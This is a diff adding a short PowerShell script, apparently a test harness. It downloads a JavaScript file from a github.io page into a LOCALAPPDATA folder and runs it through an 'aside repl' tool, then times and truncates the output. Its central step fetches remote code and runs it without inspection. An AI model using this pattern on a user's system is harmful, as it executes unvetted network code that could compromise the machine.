@@ -1,0 +1,9 @@
+$ProgressPreference='SilentlyContinue'; Clear-Host
+$env:Path=[Environment]::GetEnvironmentVariable('Path','User')+';'+$env:Path
+$d="$env:LOCALAPPDATA\hwacheon\usage"; New-Item -ItemType Directory -Force $d | Out-Null
+Invoke-WebRequest -UseBasicParsing "https://psk5147-bot.github.io/parts-inventory/deals/home/refresh.js.txt?$(Get-Random)" -OutFile "$d\refresh.js"
+aside repl --help 2>&1 | Select-String -- '--'
+$sw=[Diagnostics.Stopwatch]::StartNew()
+aside repl --account u1 --agent other --file "$d\refresh.js" 2>&1 | Out-String | % { $_.Substring(0,[math]::Min(900,$_.Length)) }
+"sec $($sw.Elapsed.TotalSeconds)"
+"END-B"
